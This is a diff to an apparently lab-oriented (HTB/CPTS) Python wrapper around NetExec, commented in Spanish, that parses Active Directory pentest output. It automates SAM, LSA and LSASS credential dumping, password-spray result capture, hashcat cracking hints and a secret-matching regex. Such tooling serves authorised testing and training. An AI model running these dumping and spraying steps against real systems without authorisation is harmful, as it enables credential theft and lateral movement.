@@ -6447,8 +6447,17 @@ def _smb_spider(res, ip, share, user):
 
 
 # Regex de secretos para el spidering de CONTENIDO (nxc --spider --content), cuando no se
-# da --pattern a mano. Busca contraseñas/claves/credenciales DENTRO de los ficheros.
-_SPIDER_SECRET_REGEX = r"passw|pwd|pword|secret|cred|connectionstring|BEGIN RSA|BEGIN OPENSSH|api[_-]?key"
+# da --pattern a mano. Busca contraseñas/claves/credenciales DENTRO de los ficheros. También lo
+# usan get-desc-users/get-info-users (ver _desc_users_hits) para detectar contraseñas filtradas
+# en 'description'/'info' de AD — patrón MUY frecuente en labs HTB/CPTS en español
+# ('contraseña inicial…', 'clave: …') que el juego de palabras en inglés no cazaba (NXC-4).
+_SPIDER_SECRET_REGEX = r"passw|pwd|pword|secret|cred|connectionstring|BEGIN RSA|BEGIN OPENSSH|api[_-]?key|contrase|clave"
+# Heurística "tiene pinta de contraseña" (NXC-4): una sola palabra (sin espacios), con letras Y
+# dígitos, de al menos 6 caracteres — para 'description'/'info' que llevan la contraseña a secas,
+# sin ninguna palabra clave delante ('Ironclad99rainbow12Harbor', 'Welcome2024!'). Deliberadamente
+# estrecha (exige AMBOS: letra y dígito) para no disparar con una descripción normal de una
+# palabra ('Contractor', 'Temporary').
+_PWD_SHAPE_RE = re.compile(r"^(?=\S+$)(?=.*[A-Za-z])(?=.*\d)\S{6,}$")
 # Una línea de resultado del spider de nxc lleva la ruta UNC del fichero ("//share/dir/f").
 _SPIDER_PATH_RE = re.compile(r"(//[^\s\[\]]+)")
 # Formato REAL de nxc 1.5.1 (smbspider.py): '//HOST/SHARE/ruta con espacios [lastm:… size:…]' o '… [dir]'.
@@ -16781,11 +16790,16 @@ def _parse_nxc_bulk_successes(out):
         # Creds»): se captura hasta el final de la línea y se le quita el tag final de nxc
         # « (Pwn3d!)»/« (Guest)» si lo hay. Antes «(\S+)» la cortaba en el primer espacio
         # («Windows Creds» → «Windows») → contraseña ganadora equivocada.
-        m = re.search(r"\[\+\]\s+(?:[^\s\\]+\\)?([^\s:]+):(.*)$", line)
+        # NXC-11: el USUARIO también puede llevar espacios (cuenta 'John Smith') — con «([^\s:]+)»
+        # el patrón entero no casaba y la credencial GANADORA del spray se perdía (user/password a
+        # None, sin ir al pool ni encadenar el volcado). El usuario es todo lo anterior al PRIMER
+        # ':' (un nombre de cuenta no lleva ':'); se corta ahí con «([^:]+?)» (no greedy) y se
+        # limpia el relleno de los extremos.
+        m = re.search(r"\[\+\]\s+(?:[^\s\\]+\\)?([^:]+?):(.*)$", line)
         pw = None
         if m:
             pw = re.sub(r"\s*\((?:Pwn3d!|Guest)\)\s*$", "", m.group(2)).rstrip() or None
-        hits.append({"user": m.group(1) if m else None,
+        hits.append({"user": m.group(1).strip() if m else None,
                      "password": pw,
                      "pwn3d": bool(re.search(r"\(Pwn3d!\)", line))})
     return hits
@@ -16803,12 +16817,26 @@ def _parse_nxc_sam(out):
     """Extrae cuentas locales de un volcado SAM de nxc ('--sam'): líneas
     'usuario:RID:hash_LM:hash_NT:::' (formato estándar secretsdump/nxc, confirmado contra
     un volcado real). Devuelve una lista de {"user", "rid", "lm_hash", "nt_hash", "blank"}
-    por cuenta — "blank" marca el hash NT constante de la contraseña vacía (MD4(''))."""
+    por cuenta — "blank" marca el hash NT constante de la contraseña vacía (MD4('')).
+
+    NXC-11: una cuenta local con ESPACIO en el nombre ('John Smith') se perdía: el regex viejo
+    ([^\\s:]+, sin espacios) escaneaba la línea entera (con el prefijo 'SMB ip puerto host'
+    delante) y, al no poder cruzar el espacio, el primer sitio donde SÍ encajaba era justo
+    'Smith:1005:…' — el hallazgo salía con usuario 'Smith' a secas. Se quita antes el prefijo de
+    nxc (_LSASSY_PREFIX_RE, igual que el resto de parsers) y se exige la línea COMPLETA
+    'usuario:RID:lm:nt:::' anclada al final — así el usuario puede llevar espacios."""
     accounts = []
-    for m in re.finditer(r"([^\s:]+):(\d+):([0-9a-fA-F]{32}):([0-9a-fA-F]{32}):::", out):
-        user, rid, lm, nt = m.groups()
-        accounts.append({"user": user, "rid": rid, "lm_hash": lm, "nt_hash": nt,
-                          "blank": nt.lower() == _NT_HASH_EMPTY})
+    for raw_line in (out or "").splitlines():
+        line = raw_line.rstrip()
+        if not line.strip():
+            continue
+        pm = _LSASSY_PREFIX_RE.match(line)
+        payload = pm.group(1) if pm else line
+        m = re.match(r"^([^:]+):(\d+):([0-9a-fA-F]{32}):([0-9a-fA-F]{32}):::$", payload)
+        if m:
+            user, rid, lm, nt = m.groups()
+            accounts.append({"user": user, "rid": rid, "lm_hash": lm, "nt_hash": nt,
+                              "blank": nt.lower() == _NT_HASH_EMPTY})
     return accounts
 
 
@@ -16915,6 +16943,13 @@ _LSASSY_PREFIX_RE = re.compile(r"^\s*\S+\s+\S+\s+\d+\s+\S+\s+(.*)$")
 # 'aad3b435b51404eeaad3b435b51404ee', NT el hash real). Dominio puede venir vacío ("").
 _LSASSY_CRED_RE = re.compile(r"^([^\\]*)\\(\S+)\s+(.+)$")
 _LSASSY_HASH_RE = re.compile(r"^[0-9a-fA-F]{32}(:[0-9a-fA-F]{32})?$")
+# NXC-11: una cuenta con ESPACIO en el nombre ('John Smith') se partía con el regex de arriba
+# (\S+, sin espacios) — se quedaba con 'Smith' como usuario y 'password' con el trozo de antes
+# metido dentro. Cuando el secreto es un HASH (formato fijo, 32 hex o LM:NT) se puede anclar al
+# FINAL de la línea sin ambigüedad y dejar que el usuario se lleve todo lo de en medio, espacios
+# incluidos; para una contraseña en claro (forma libre) no hay forma fiable de saber dónde acaba
+# el usuario y empieza la contraseña, así que ese caso sigue como antes (limitación conocida).
+_LSASSY_CRED_HASH_RE = re.compile(r"^([^\\]*)\\(.+?)\s+([0-9a-fA-F]{32}(?::[0-9a-fA-F]{32})?)$")
 # write_tickets(): context.log.success(f"Saved {ticket_count} Kerberos ticket(s) to {self.save_dir}")
 # — self.save_dir es una ruta LOCAL (en tu máquina, NXC_PATH/modules/lsassy por defecto), no en el objetivo.
 _LSASSY_TICKETS_RE = re.compile(r"Saved (\d+) Kerberos ticket\(s\) to (\S.*)$")
@@ -16986,6 +17021,12 @@ def _parse_lsassy(out):
             continue
         if payload.startswith("["):   # banner de conexión/estado de nxc, NUNCA una credencial real
             continue
+        cm = _LSASSY_CRED_HASH_RE.match(payload)   # NXC-11: probar primero el usuario-con-espacios+hash
+        if cm:
+            domain, user, secret = cm.group(1), cm.group(2), cm.group(3)
+            full_user = f"{domain}\\{user}" if domain else user
+            creds.append((full_user, secret, True))
+            continue
         cm = _LSASSY_CRED_RE.match(payload)
         if not cm:
             continue
@@ -17020,26 +17061,44 @@ def _nxc_modname_trunc(n):
 def _nxc_split_by_module(out, module_names):
     """Divide la salida de un batched 'nxc ... -M a -M b -M c' en sub-salidas por módulo.
     Devuelve dict {module_name_original: '\\n'.join(lines)} — las líneas de banner del
-    protocolo (SMB/LDAP/…) se descartan. Puro → testeable sin red."""
-    # Comparación SIN distinguir mayúsculas: nxc imprime 'GPP_AUTO...', 'ENUM_CA', 'MAQ' (ver
-    # _nxc_modname_trunc). Antes se comparaba el nombre en minúsculas tal cual y NINGUNA línea
-    # real casaba: los cinco lotes de módulos devolvían siempre "sin hallazgos".
+    protocolo (SMB/LDAP/…) se descartan. Puro → testeable sin red.
+
+    NXC-7: nxc solo repite el prefijo 'módulo host puerto hostname' en la 1ª línea FÍSICA de
+    cada log.highlight() — una salida de VARIAS líneas de un mismo highlight (keepass_discover
+    con varios ficheros encontrados: smb.py une execute() con '\\n', pero keepass_discover.py
+    separa por '\\r\\n' — no hay '\\r', así que el módulo acaba llamando a highlight() UNA sola
+    vez con todas las rutas pegadas por '\\n') sigue en líneas SUELTAS sin ningún prefijo. Antes
+    esas líneas no casaban ni con un módulo conocido ni con _NXC_PROTO_PREFIXES y se perdían
+    ENTERAS (ni rastro en ningún per_mod[...]) — con keepass_discover, solo se veía el PRIMER
+    fichero. Aquí se asignan al ÚLTIMO módulo visto (una línea de banner de protocolo O de otro
+    módulo cierra el bloque). El ruido interno de nxc (--verbose) se limpia ANTES: sin esto, esas
+    líneas de logging se colarían como "continuación" del último módulo."""
+    out = _strip_nxc_noise("nxc", out or "")
     trunc_to_orig = [(_nxc_modname_trunc(n).lower(), n) for n in module_names]
     per_mod = {n: [] for n in module_names}
-    for line in (out or "").splitlines():
+    last_mod = None
+    for line in out.splitlines():
         if not line.strip():
             continue
         m = re.match(r"^(\S+)\s", line)
         if not m:
+            if last_mod:
+                per_mod[last_mod].append(line)
             continue
         first = m.group(1)
         if first in _NXC_PROTO_PREFIXES:
-            continue   # banner del protocolo, no es un módulo
+            last_mod = None   # banner del protocolo: cierra el bloque del módulo anterior
+            continue
         first = first.lower()
+        matched = False
         for trunc, orig in trunc_to_orig:
             if first == trunc:
                 per_mod[orig].append(line)
+                last_mod = orig
+                matched = True
                 break
+        if not matched and last_mod:
+            per_mod[last_mod].append(line)
     return {n: "\n".join(lines) for n, lines in per_mod.items()}
 
 
@@ -17209,25 +17268,34 @@ def _parse_winscp(out):
     return creds
 
 
+_PUTTY_KEY_FOUND_RE = re.compile(r'^\[\+\]\s*Private key found for user "([^"]+)", saved to (\S+)$')
+
+
 def _putty_blocks(out):
     """Bloques de sesión de putty.extract_session() (nxc v1.5.1): tras '[+] Private key found for
-    user …' (clave descargada) o '[+] Found proxy credentials for user …' (credenciales de proxy)
-    van, uno por highlight, 'Sessionname:', 'Host: H:port', 'Protocol:' y — solo en el bloque de
-    proxy — 'Proxy Host:', 'Proxy Username:', 'Proxy Password:'. Devuelve una lista de dicts con
-    'kind' ('key'|'proxy'). Puro."""
-    blocks, cur, kind = [], None, None
+    user "X", saved to RUTA' (clave descargada, con el usuario de Windows dueño de la sesión y la
+    ruta LOCAL exacta donde nxc la guardó) o '[+] Found proxy credentials for user …' (credenciales
+    de proxy) van, uno por highlight, 'Sessionname:', 'Host: H:port', 'Protocol:' y — solo en el
+    bloque de proxy — 'Proxy Host:', 'Proxy Username:', 'Proxy Password:'. Devuelve una lista de
+    dicts con 'kind' ('key'|'proxy'); el bloque 'key' lleva además 'owner' y 'local_path'
+    (NXC-14a: antes se descartaban, y el informe no podía dar la ruta REAL del fichero .sec que
+    nxc ya había descargado ni decir de quién era la sesión)."""
+    blocks, cur, kind, owner, local_path = [], None, None, None, None
     for payload in _nxc_payload_lines(out, keep_marked=True):
-        if payload.startswith("[+] Private key found"):
-            kind = "key"
+        km = _PUTTY_KEY_FOUND_RE.match(payload)
+        if km:
+            kind, owner, local_path = "key", km.group(1), km.group(2)
             continue
         if payload.startswith("[+] Found proxy credentials"):
-            kind = "proxy"
+            kind, owner, local_path = "proxy", None, None
             continue
         m = re.match(r"^(Sessionname|Host|Protocol|Proxy Host|Proxy Username|Proxy Password):\s*(.*)$", payload)
         if not m or kind is None:
             continue
         if m.group(1) == "Sessionname":
             cur = {"kind": kind}
+            if kind == "key":
+                cur["owner"], cur["local_path"] = owner, local_path
             blocks.append(cur)
         if cur is not None:
             cur[m.group(1)] = m.group(2).strip()
@@ -17237,10 +17305,14 @@ def _putty_blocks(out):
 def _parse_putty_sessions(out):
     """Sesiones PuTTY con CLAVE PRIVADA ('[+] Private key found for user …' seguido de
     'Sessionname: S' / 'Host: H:port' / 'Protocol: P') — confirmado en nxc/modules/putty.py.
-    Devuelve [(session, host, protocol)]. El módulo descarga la clave a tu máquina
-    (nxc_path/modules/PuTTY). Los bloques 'Found proxy credentials' NO son una clave: van aparte
-    en _parse_putty_proxy."""
-    return [(b["Sessionname"], b["Host"], b.get("Protocol") or "ssh")
+    Devuelve [(session, host, protocol, owner, local_path)]. El módulo descarga la clave a tu
+    máquina (nxc_path/modules/PuTTY) en FORMATO PPK (.sec es solo el nombre de fichero que le da
+    el módulo, el contenido sigue siendo PuTTY, NO OpenSSH — ssh la rechaza tal cual; hace falta
+    puttygen antes, ver NXC-14a). 'session' es la etiqueta que el usuario le puso a la sesión EN
+    PuTTY, no necesariamente su usuario de login remoto — 'owner' es el usuario de WINDOWS dueño
+    del perfil (tampoco es el de login remoto, pero al menos no se inventa). Los bloques 'Found
+    proxy credentials' NO son una clave: van aparte en _parse_putty_proxy."""
+    return [(b["Sessionname"], b["Host"], b.get("Protocol") or "ssh", b.get("owner") or "?", b.get("local_path") or "")
             for b in _putty_blocks(out) if b["kind"] == "key" and b.get("Sessionname") and b.get("Host")]
 
 
@@ -17256,16 +17328,31 @@ def _parse_putty_proxy(out):
 def _parse_keepass_discover(out):
     """context.log.highlight('Found process "X" with PID N (user U)') / 'Found FILE' —
     confirmado en nxc/modules/keepass_discover.py. Devuelve {'processes':[(name,pid,user)],
-    'files':[path]}."""
+    'files':[path]}.
+
+    NXC-7: keepass_discover.py (v1.5.1) hace UN solo context.log.highlight(f"Found {file}")
+    por CADA fichero que encuentra — en principio una línea con prefijo por fichero. Pero su
+    propio bug (separa por '\\r\\n' lo que connection.execute() une con '\\n', ver
+    _nxc_split_by_module) hace que TODAS las rutas lleguen pegadas dentro de un ÚNICO 'file' con
+    saltos de línea reales: nxc solo pone el prefijo 'Found ' en la 1ª línea física, las
+    siguientes rutas llegan SUELTAS (sin 'Found ' ni prefijo de módulo) — _nxc_split_by_module ya
+    las asigna al módulo, pero aquí hay que seguir aceptándolas como fichero mientras no empiece
+    otra cosa reconocida (un 'Found process "..."' o el final del bloque)."""
     procs, files = [], []
+    expect_file_continuation = False
     for payload in _nxc_payload_lines(out):
         m = re.match(r'^Found process "([^"]+)" with PID (\d+) \(user ([^)]+)\)$', payload)
         if m:
             procs.append((m.group(1), m.group(2), m.group(3)))
+            expect_file_continuation = False
             continue
         m = re.match(r"^Found (.+)$", payload)
         if m:
             files.append(m.group(1).strip())
+            expect_file_continuation = True
+            continue
+        if expect_file_continuation and payload.strip():
+            files.append(payload.strip())
     return {"processes": procs, "files": files}
 
 
@@ -18108,47 +18195,80 @@ def _parse_dump_computers(out):
     return comps
 
 
+_NXC_USER_RECORD_RE = re.compile(r"^User:\s*\S")
+
+
+def _nxc_join_user_record_lines(out):
+    """Une las líneas de continuación de un registro 'User: X <etiqueta>: valor' (get-desc-users/
+    get-info-users/get-userPassword/get-unixUserPassword). nxc solo repite el prefijo 'PROTO ip
+    puerto host' en la PRIMERA línea FÍSICA de cada log.highlight() — una description/info con un
+    '\\n' real dentro (frecuente: "Contraseña inicial\\nHola123!") sigue en líneas sueltas sin ese
+    prefijo ni 'User: ', que _nxc_payload_lines trataba como un payload aparte (no empieza por
+    '[') y los parsers, al no casar '^User:', las descartaban en silencio — NXC-4: solo se veía la
+    1ª línea del valor. Aquí se pegan a la línea anterior. Puro → testeable sin red."""
+    joined = []
+    for payload in _nxc_payload_lines(out):
+        if joined and not _NXC_USER_RECORD_RE.match(payload):
+            joined[-1] = joined[-1] + " " + payload.strip()
+        else:
+            joined.append(payload)
+    return joined
+
+
 def _desc_users_hits(out):
     """Usuarios de `nxc ldap -M get-desc-users` cuya DESCRIPCIÓN parece una contraseña. El módulo
     (v1.5.1) imprime por usuario, con highlight, f"User: {sAMAccountName} description: {desc}".
-    El regex de 'parece secreto' (_SPIDER_SECRET_REGEX) se aplica SOLO a la descripción: sobre la
-    salida cruda casaba con la línea de login '[+] dom\\user:Password123!' y daba un hallazgo
-    falso aunque ninguna descripción tuviera nada. Devuelve [(user, description)]. Puro."""
+    El regex de 'parece secreto' (_SPIDER_SECRET_REGEX, ya con 'contrase'/'clave' — NXC-4) se
+    aplica SOLO a la descripción: sobre la salida cruda casaba con la línea de login
+    '[+] dom\\user:Password123!' y daba un hallazgo falso aunque ninguna descripción tuviera
+    nada. También cuela una descripción sin NINGUNA palabra clave pero con pinta de contraseña
+    (_PWD_SHAPE_RE: una palabra con letras Y dígitos, p. ej. 'Ironclad99rainbow12Harbor') — el
+    caso real más citado en labs HTB/CPTS, que antes no generaba ni hallazgo. Devuelve
+    [(user, description)]. Puro."""
     per = _nxc_split_by_module(out or "", ("get-desc-users",))["get-desc-users"]
     hits = []
-    for payload in _nxc_payload_lines(per):
+    for payload in _nxc_join_user_record_lines(per):
         m = re.match(r"^User:\s*(.+?)\s+description:\s*(.*)$", payload)
-        if m and re.search(_SPIDER_SECRET_REGEX, m.group(2), re.I):
+        if m and (re.search(_SPIDER_SECRET_REGEX, m.group(2), re.I) or _PWD_SHAPE_RE.match(m.group(2).strip())):
             hits.append((m.group(1), m.group(2).strip()))
     return hits
 
 
 def _parse_get_info_users(out):
     """nxc/modules/get-info-users.py: 'User: NAME  Info: INFO' — confirmado en su source.
-    Devuelve [(user, info)]."""
+    Devuelve [(user, info)].
+
+    NXC-11: '(\\S+)' para el usuario se comía una cuenta con ESPACIO en el nombre ('John Smith')
+    y dejaba solo 'Smith'. Se corta por la etiqueta fija 'Info:' en vez de por el primer espacio —
+    el módulo rellena el usuario con '{:<20}' (relleno de espacios), así que '.+?' no greedy hasta
+    'Info:' coge el nombre completo y el .strip() de después quita el relleno."""
     users = []
-    for payload in _nxc_payload_lines(out):
-        m = re.match(r"^User:\s*(\S+)\s+Info:\s*(.+?)\s*$", payload)
+    for payload in _nxc_join_user_record_lines(out):
+        m = re.match(r"^User:\s*(.+?)\s+Info:\s*(.+?)\s*$", payload)
         if m:
             users.append((m.group(1).strip(), m.group(2).strip()))
     return users
 
 
 def _parse_get_user_password(out):
-    """nxc/modules/get-userPassword.py: 'User: NAME userPassword: PW' — confirmado en su source."""
+    """nxc/modules/get-userPassword.py: 'User: NAME userPassword: PW' — confirmado en su source.
+    NXC-11: corta por la etiqueta 'userPassword:' en vez del primer espacio (ver
+    _parse_get_info_users) — así una cuenta con espacio en el nombre no pierde parte de él."""
     users = []
-    for payload in _nxc_payload_lines(out):
-        m = re.match(r"^User:\s*(\S+)\s+userPassword:\s*(.+?)\s*$", payload)
+    for payload in _nxc_join_user_record_lines(out):
+        m = re.match(r"^User:\s*(.+?)\s+userPassword:\s*(.+?)\s*$", payload)
         if m:
             users.append((m.group(1).strip(), m.group(2).strip()))
     return users
 
 
 def _parse_get_unix_user_password(out):
-    """nxc/modules/get-unixUserPassword.py: 'User: NAME unixUserPassword: PW'."""
+    """nxc/modules/get-unixUserPassword.py: 'User: NAME unixUserPassword: PW'.
+    NXC-11: corta por la etiqueta 'unixUserPassword:' en vez del primer espacio (ver
+    _parse_get_info_users)."""
     users = []
-    for payload in _nxc_payload_lines(out):
-        m = re.match(r"^User:\s*(\S+)\s+unixUserPassword:\s*(.+?)\s*$", payload)
+    for payload in _nxc_join_user_record_lines(out):
+        m = re.match(r"^User:\s*(.+?)\s+unixUserPassword:\s*(.+?)\s*$", payload)
         if m:
             users.append((m.group(1).strip(), m.group(2).strip()))
     return users
@@ -18168,32 +18288,86 @@ def _parse_subnets(out):
 
 
 def _parse_gpp_privileges(out):
-    """nxc/modules/gpp_privileges.py: 'PrivilegeName: trustee1, trustee2' por cada priv
-    extraído del GPO Default Domain Policy."""
-    privs = []
-    for payload in _nxc_payload_lines(out):
+    """nxc/modules/gpp_privileges.py: recorre TODOS los GptTmpl.inf de SYSVOL (no solo el de la
+    Default Domain Policy) y por cada uno hace '[+] Privileges extracted from <ruta>:' seguido de
+    una línea '<Priv>: trustee1, trustee2' POR PRIVILEGIO. Devuelve [(gpo_path, priv,
+    [trustees])] — antes solo devolvía (priv, trustees) sin decir de qué GPO venía (NXC-9/
+    SMB-17): un 2º GptTmpl.inf que diera el MISMO privilegio a un titular distinto del de la
+    política por defecto se perdía al deduplicar solo por el nombre del privilegio. Usa
+    keep_marked=True para leer la línea '[+] Privileges extracted from…' (log.success, con
+    marcador) y saber a qué GPO atribuir lo que sigue."""
+    entries = []
+    cur_path = "GPO sin identificar"
+    for payload in _nxc_payload_lines(out, keep_marked=True):
+        m = re.match(r"^\[[+*]\]\s*Privileges extracted from (.+):\s*$", payload)
+        if m:
+            cur_path = m.group(1).strip()
+            continue
+        if payload.startswith("["):
+            continue   # otro marcador ('Found GptTmpl.inf: …', warning…): no aporta privilegios
         m = re.match(r"^(Se[A-Z]\w+(?:Privilege|Right)):\s*(.+?)\s*$", payload)
         if m:
-            privs.append((m.group(1), [t.strip() for t in m.group(2).split(",") if t.strip()]))
-    return privs
+            entries.append((cur_path, m.group(1), [t.strip() for t in m.group(2).split(",") if t.strip()]))
+    return entries
 
 
 _GPP_DANGEROUS_PRIVS = frozenset({
     "SeImpersonatePrivilege", "SeAssignPrimaryTokenPrivilege", "SeBackupPrivilege",
     "SeRestorePrivilege", "SeDebugPrivilege", "SeLoadDriverPrivilege", "SeTcbPrivilege",
     "SeTakeOwnershipPrivilege", "SeCreateTokenPrivilege"})
+# Titulares de la política de GPO por defecto de CUALQUIER dominio/DC (Default Domain
+# (Controllers) Policy) — resueltos por resolve_sid() del propio módulo (ver WELL_KNOWN_SIDS en
+# nxc/modules/gpp_privileges.py v1.5.1): S-1-5-32-544 → "Administrators" (sin 'BUILTIN\\'),
+# S-1-5-32-548/549/550 → Account/Server/Print Operators, S-1-5-32-551 → Backup Operators,
+# S-1-5-19/20 → "NT Authority" (el módulo mapea AMBAS al mismo texto). S-1-5-80-* (NT Service) y
+# S-1-5-90-0 (Window Manager\DWM) son SIDs del propio sistema, no de un usuario/grupo real, y
+# tampoco están en WELL_KNOWN_SIDS → salen como SID sin resolver, también de fábrica.
+_GPP_PRIV_DEFAULT_TRUSTEES = frozenset({
+    "Administrators", "Backup Operators", "Server Operators", "Print Operators",
+    "Account Operators", "NT Authority"})
+_GPP_PRIV_DEFAULT_SID_PREFIXES = ("S-1-5-80", "S-1-5-90-0")
+
+
+def _gpp_priv_is_default_trustee(t):
+    """¿Este titular es uno de los que trae CUALQUIER DC por defecto (ver _GPP_PRIV_DEFAULT_*)?
+    Puro."""
+    t = (t or "").strip()
+    return t in _GPP_PRIV_DEFAULT_TRUSTEES or t.startswith(_GPP_PRIV_DEFAULT_SID_PREFIXES)
 
 
 def _gpp_priv_findings(res, u, out, seen):
     """Hallazgos de 'nxc smb -M gpp_privileges' (privilegios que asignan los GPO, con los SIDs ya
-    resueltos). Devuelve True si el módulo dio algún privilegio. Testeable sin red."""
-    hit = False
-    for priv, trustees in _parse_gpp_privileges(out):
-        hit = True
-        _add_once(res, "alta" if priv in _GPP_DANGEROUS_PRIVS else "info",
-                  f"SMB (cred {u}): GPO asigna '{priv}' a {', '.join(trustees[:5])}"
-                  + (" …" if len(trustees) > 5 else ""),
-                  f"gpp_priv {priv}", seen)
+    resueltos). NXC-9/SMB-17: agrupa por privilegio los titulares de TODAS las GPO que lo
+    reparten (antes se dedupeaba solo por el NOMBRE del privilegio: una 2ª GPO con el mismo
+    privilegio pero otro titular desaparecía) y solo sube a 'alta' cuando hay un titular que NO
+    es de fábrica (ver _gpp_priv_is_default_trustee) — en cualquier DC, la Default Domain
+    (Controllers) Policy reparte 6-7 privilegios peligrosos a Administrators/Backup Operators/…,
+    y antes esto solo generaba igual número de 'alta' por host, tapando el hallazgo real. Los
+    privilegios SOLO con titulares de fábrica se resumen en UNA 'info'. Devuelve True si el
+    módulo dio algún privilegio. Testeable sin red."""
+    by_priv = {}
+    for _gpo_path, priv, trustees in _parse_gpp_privileges(out):
+        slot = by_priv.setdefault(priv, [])
+        for t in trustees:
+            if t not in slot:
+                slot.append(t)
+    hit = bool(by_priv)
+    default_only = []
+    for priv, trustees in by_priv.items():
+        non_default = [t for t in trustees if not _gpp_priv_is_default_trustee(t)]
+        if non_default:
+            _add_once(res, "alta" if priv in _GPP_DANGEROUS_PRIVS else "info",
+                      f"SMB (cred {u}): GPO asigna '{priv}' a {', '.join(trustees[:5])}"
+                      + (" …" if len(trustees) > 5 else "")
+                      + f" — titular(es) NO de fábrica: {', '.join(non_default)}",
+                      f"gpp_priv {priv}", seen)
+        else:
+            default_only.append(priv)
+    if default_only:
+        _add_once(res, "info",
+                  f"SMB (cred {u}): el resto de privilegios de GPO van a titulares de fábrica de "
+                  "cualquier DC (Administrators/Backup Operators/…): " + ", ".join(sorted(default_only)),
+                  "gpp_priv default-only", seen)
     return hit
 
 
@@ -18346,8 +18520,13 @@ def _unchecked_finding(res, mod, out, prefix="SMB"):
 
 
 def _dump_sam(res, base_cmd, shown_base, ip, p, pool):
+    """Devuelve también si el LOGIN de este nxc (proceso nuevo, no comparte estado con el que
+    dio Pwn3d!) salió bien — _dump_sam_lsa usa esto para cortar la cadena si falla (NXC-1/NXC-5:
+    antes, un login rechazado -p.ej. STATUS_NOT_SUPPORTED por NTLM restringido- dejaba los 6
+    volcados en silencio, sin hallazgo ni hueco de cobertura, y el informe parecía limpio)."""
     rc, out = run_capture(base_cmd + ["--sam"], timeout=90, quiet=True)
     out = out or ""
+    login_ok = _nxc_login_ok(out)
     accounts = _parse_nxc_sam(out)
     safe_out = _mask_out(out, p)
     _step(res, shown_base + " --sam", bool(accounts), safe_out,
@@ -18398,11 +18577,24 @@ def _dump_sam(res, base_cmd, shown_base, ip, p, pool):
             if (acc["user"] and not acc["user"].endswith("$")
                     and not acc["blank"] and acc["rid"] not in _SAM_BUILTIN_DISABLED_RIDS):
                 _pool_add(pool, acc["user"], acc["nt_hash"], True)
+    if rc is None:   # NXC-5: timeout REAL (no un rechazo de credencial) — el hueco ya queda anotado aquí;
+        # _dump_sam_lsa corta la cadena igual, pero devolvemos None para que NO lo repita como si la
+        # credencial hubiera fallado el login (motivo distinto: la conexión se quedó colgada, no rechazada).
+        _add_gap(res, "SAM/LSA/LSASS/IIS/loot NO comprobado: el comando '--sam' superó el timeout de 90s")
+        return None
+    return login_ok
 
 
 def _dump_lsa(res, base_cmd, shown_base, ip, p, pool):
     rc2, out2 = run_capture(base_cmd + ["--lsa"], timeout=90, quiet=True)
     out2 = out2 or ""
+    # NXC-5/SMB-10: con --verbose (forzado para fiabilidad, ver _ensure_nxc_verbose) un login
+    # FALLIDO deja líneas de log INFO de la librería ('hostname=…, kerberos=False,' / 'Creating
+    # SMBv1 connection...') que _parse_nxc_lsa, generoso a propósito, metía en "raw" — y "raw" ya
+    # cuenta como hallazgo (lsa_hit), así que el paso salía en VERDE (ok=True) sin haber volcado
+    # nada. Quitar el ruido ANTES de parsear (no solo antes de mostrar, que ya hacía _step) deja
+    # "raw" vacío en ese caso.
+    out2 = _strip_nxc_noise(shown_base, out2)
     lsa = _parse_nxc_lsa(out2)
     lsa_hit = bool(lsa["dpapi"] or lsa["nlkm"] or lsa["mscache"] or lsa["machine"]
                    or lsa["creds"] or lsa["raw"])
@@ -18455,9 +18647,11 @@ def _dump_lsa(res, base_cmd, shown_base, ip, p, pool):
         _attach_cmd(res, _nlkm_f, [
             "hashcat -m 2100 <hashes_DCC2> /usr/share/wordlists/rockyou.txt"
             "   # NL$KM descifra los DCC2 cacheados (ya volcados por --lsa); crackéalos offline"])
+    if rc2 is None:   # NXC-5: timeout → "sin secretos" no es lo mismo que "no se llegó a volcar"
+        _add_gap(res, "LSA secrets ('--lsa') NO comprobado: el comando superó el timeout de 90s")
 
 
-def _dump_lsassy(res, base_cmd, shown_base, ip, p, pool):
+def _dump_lsassy(res, base_cmd, shown_base, ip, p, pool, use_krb=False):
     # lsassy: volcado de MEMORIA de lsass.exe (método por defecto 'comsvcs' = comsvcs.dll
     # MiniDump). A diferencia de --sam (solo cuentas LOCALES) y --lsa (secretos EN REPOSO:
     # servicios/DPAPI/NL$KM), esto saca la credencial de CUALQUIER sesión con token activo
@@ -18467,6 +18661,25 @@ def _dump_lsassy(res, base_cmd, shown_base, ip, p, pool):
     # ATP/Sysmon Event 10) y puede fallar limpio con Credential Guard o LSA en modo
     # protegido (RunAsPPL) aunque la cuenta SÍ sea admin real — nxc ya lo encaja como "sin
     # botín" en ese caso, igual que cualquier otro módulo sin hallazgo.
+    #
+    # use_krb (NXC-1): el propio módulo (nxc/modules/lsassy.py, on_admin_login) abre su PROPIA
+    # sesión SMB con Session.get_session(password=…, nthash=…) — sin ningún parámetro Kerberos,
+    # confirmado contra el código fuente de v1.5.1 — así que con NTLM restringido/deshabilitado
+    # en el DC (el caso que motiva '-k' en base_cmd) esa sesión interna falla SIEMPRE con
+    # "Couldn't connect to remote host", acierte o no acierte la credencial. No se lanza: se deja
+    # como NO comprobado y se ofrece nanodump/handlekatz/procdump, que SÍ heredan el Kerberos de
+    # la conexión principal (reciben 'connection' ya autenticada, no abren una sesión propia).
+    if use_krb:
+        _step(res, shown_base + " -M lsassy", False, "",
+              note="omitido: lsassy abre su PROPIA sesión SMB sin soporte Kerberos (lsassy.py: "
+                   "Session.get_session) — con NTLM restringido en el DC fallaría SIEMPRE, acierte o "
+                   "no la credencial; usa nanodump/handlekatz/procdump (sí heredan el Kerberos de la conexión)")
+        _add_gap(res, "LSASS (lsassy) NO comprobado: el módulo no admite Kerberos y el DC tiene NTLM restringido")
+        res["next"].append(
+            # shown_base YA lleva '-k' (viene de _dump_sam_lsa con use_krb=True): no se repite aquí.
+            f"{shown_base} -M nanodump   # alternativa a lsassy con Kerberos: nanodump usa la conexión "
+            "ya autenticada (a diferencia de lsassy, que abre la suya propia sin soporte Kerberos)")
+        return
     rc3, out3 = run_capture(base_cmd + ["-M", "lsassy"], timeout=180, quiet=True)
     out3 = out3 or ""
     lsassy_creds, lsassy_tickets = _parse_lsassy(out3)
@@ -18475,6 +18688,8 @@ def _dump_lsassy(res, base_cmd, shown_base, ip, p, pool):
           note="Pwn3d! por SMB → volcado de MEMORIA de lsass.exe (lsassy): credenciales de cualquier "
                "sesión activa en la máquina — MÁS RUIDOSO que --sam/--lsa (IOC vigilado por EDR/Defender); "
                "puede fallar limpio con Credential Guard / LSA en modo protegido (RunAsPPL)")
+    if rc3 is None:   # NXC-5: timeout → sin hallazgo NO quiere decir "sin sesión activa", sino "no se llegó a ver"
